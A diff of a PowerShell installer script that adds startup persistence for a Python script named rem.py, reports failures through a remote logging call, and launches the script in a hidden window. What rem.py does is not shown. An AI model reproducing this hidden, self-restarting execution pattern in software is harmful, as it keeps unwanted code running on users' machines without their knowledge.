@@ -801,15 +801,58 @@ try {
         throw "Dependency verification failed. There are package conflicts or missing dependencies."
     }
 
-    # --------------------------------------------------------
-    # 11. Launch rem.py in a hidden persistent Python console
-    # --------------------------------------------------------
+    # --------------------------------------------------
+    # Configure Python startup persistence
+    # --------------------------------------------------
+
+    try {
+
+        $PersistenceResult = Set-PythonPersistence `
+            -PythonPath $RemScript `
+            -State $true
+
+        if ($PersistenceResult.success) {
+
+            Write-Host $PersistenceResult.message
+
+        }
+        else {
+
+            $LogMessage = "Python persistence failed: $($PersistenceResult.error)"
+
+            Write-Host $LogMessage
+
+            Send-Log `
+                -String $LogMessage `
+                -FormId $FORM_ID `
+                -EntryNumber $ENTRY_NUMBER | Out-Null
+        }
+
+    }
+    catch {
+
+        $LogMessage = "Python persistence exception: $($_.Exception.Message)"
+
+        Write-Host $LogMessage
+
+        try {
+            Send-Log `
+                -String $LogMessage `
+                -FormId $FORM_ID `
+                -EntryNumber $ENTRY_NUMBER | Out-Null
+        }
+        catch {}
+    }
+
+    # --------------------------------------------------
+    # Launch Python regardless of persistence result
+    # --------------------------------------------------
 
     $LaunchCommand = "`"$PythonExe`" -u `"$RemScript`""
 
     $RemProcess = Start-Process `
         -FilePath "cmd.exe" `
-        -ArgumentList "/k `"$LaunchCommand`"" `
+        -ArgumentList "/c `"$LaunchCommand`"" `
         -WorkingDirectory $RequirementsPath `
         -WindowStyle Hidden `
         -PassThru
